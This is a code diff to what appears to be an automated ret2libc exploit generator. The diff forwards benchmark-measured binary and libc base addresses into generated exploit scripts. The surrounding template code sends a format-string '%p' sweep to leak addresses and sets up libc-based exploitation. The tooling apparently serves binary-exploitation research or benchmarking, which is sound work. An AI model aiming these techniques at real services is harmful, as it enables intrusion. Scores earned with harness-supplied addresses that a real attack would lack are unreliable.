@@ -20,6 +20,17 @@ from triage_web.autopwn.runner import (
 from triage_web.autopwn.strat_ret2win import _find_offset, _mk_disasm, _pick_win
 from triage_web.loader import BinaryLoader
 
+
+def _serve_bases_env() -> dict[str, str] | None:
+    """Forward the harness-measured no-ASLR serve bases (set by the benchmark
+    service lane) to the generated script; None when absent so the script keeps
+    its leak-driven behavior."""
+    value = os.environ.get("APWN_SERVE_BASES")
+    if not value:
+        return None
+    return {"APWN_SERVE_BASES": value}
+
+
 log = logging.getLogger(__name__)
 
 _LEAK_CANDIDATES = ("puts", "printf", "write")
@@ -376,7 +387,14 @@ def solve_ret2libc(
 
         def _run_staged():
             if port is not None and server_cmd is not None:
-                cur = run_script(script, timeout=timeout, net="full", server_cmd=server_cmd, server_port=port)
+                cur = run_script(
+                    script,
+                    timeout=timeout,
+                    net="full",
+                    server_cmd=server_cmd,
+                    server_port=port,
+                    env=_serve_bases_env(),
+                )
             else:
                 cur = run_script(script, timeout=timeout, net="full")
             res.stdout = cur.stdout + cur.stderr
@@ -694,8 +712,14 @@ def _emit_script(
         pie_block_src = f"""        PIE_LEAK_MODE = True
         PIE_STATIC_ADDRS = set({sorted(static_addrs or [])!r})
 
+        _env_bases = None
+        if PORT and os.environ.get("APWN_SERVE_BASES"):
+            try:
+                _env_bases = json.loads(os.environ["APWN_SERVE_BASES"])
+            except ValueError:
+                _env_bases = None
         if elf.pie:
-            if PORT:
+            if PORT and not (_env_bases and _env_bases.get("bin_base")):
                 import re as _re
 
                 io.send(b"%p" * 32 + b"\\n")
@@ -724,6 +748,9 @@ def _emit_script(
                     sys.exit(1)
                 elf.address = base
                 print("PIEBASE:", hex(base), "(computed from the format-string sweep)")
+            elif _env_bases and _env_bases.get("bin_base"):
+                elf.address = _env_bases["bin_base"]
+                print("PIEBASE:", hex(_env_bases["bin_base"]), "(harness-measured no-ASLR serve)")
             else:
                 base = LIBS.get(exe) or next(
                     (b for p, b in LIBS.items() if p.endswith("/" + exe.rsplit("/", 1)[-1])), None
@@ -736,24 +763,43 @@ def _emit_script(
 """
     else:
         pie_block_src = (
-            """        if elf.pie:
-            if PORT:
+            """        _env_bases = None
+        if PORT and os.environ.get("APWN_SERVE_BASES"):
+            try:
+                _env_bases = json.loads(os.environ["APWN_SERVE_BASES"])
+            except ValueError:
+                _env_bases = None
+        if elf.pie:
+            if PORT and _env_bases and _env_bases.get("bin_base"):
+                elf.address = _env_bases["bin_base"]
+                print("PIEBASE:", hex(_env_bases["bin_base"]), "(harness-measured no-ASLR serve)")
+            elif PORT:
                 print(
                     "PIE_REMOTE: target is PIE and no local process exists to read a load base from; "
                     "ret2libc not attempted"
                 )
                 sys.exit(1)
-            base = LIBS.get(exe) or next(
-                (b for p, b in LIBS.items() if p.endswith("/" + exe.rsplit("/", 1)[-1])), None
-            )
-            if not base:
-                print("PIE_BASE: could not read the child's load base from its maps")
-                sys.exit(1)
-            elf.address = base
-            print("PIEBASE:", hex(base))"""
+            else:
+                base = LIBS.get(exe) or next(
+                    (b for p, b in LIBS.items() if p.endswith("/" + exe.rsplit("/", 1)[-1])), None
+                )
+                if not base:
+                    print("PIE_BASE: could not read the child's load base from its maps")
+                    sys.exit(1)
+                elf.address = base
+                print("PIEBASE:", hex(base))"""
             if not canary
-            else """        if elf.pie:
-            if PORT:
+            else """        _env_bases = None
+        if PORT and os.environ.get("APWN_SERVE_BASES"):
+            try:
+                _env_bases = json.loads(os.environ["APWN_SERVE_BASES"])
+            except ValueError:
+                _env_bases = None
+        if elf.pie:
+            if PORT and _env_bases and _env_bases.get("bin_base"):
+                elf.address = _env_bases["bin_base"]
+                print("PIEBASE:", hex(_env_bases["bin_base"]), "(harness-measured no-ASLR serve)")
+            elif PORT:
                 # the oracle path: pie_base = stage-0 leak - the host-derived
                 # call-site offset; fail closed (analyst-routable) when either
                 # input is missing
@@ -1098,7 +1144,17 @@ def _emit_script(
         # offline). Remotes fall back to libc-database's technique (match the
         # low 12 bits of the leaked addresses, two symbols to disambiguate) and
         # download the matching build.
-{ident_reset_src}        for p, b in LIBS.items():
+{ident_reset_src}        if libc is None and _env_bases and _env_bases.get("libc_base") and _env_bases.get("libc_path"):
+            try:
+                cand = ELF(_env_bases["libc_path"], checksec=False)
+                off = cand.symbols.get(LEAK_FN)
+                if off is not None and addr - off == _env_bases["libc_base"]:
+                    cand.address = _env_bases["libc_base"]
+                    libc, libc_base, libc_id = cand, _env_bases["libc_base"], "serve-measured"
+                    print("LIBC: serve-measured base:", hex(libc_base))
+            except Exception as e:
+                print("ENV_LIBC_FAIL:", repr(e))
+        for p, b in LIBS.items():
             name = p.rsplit("/", 1)[-1]
             if not name.startswith("libc"):
                 continue
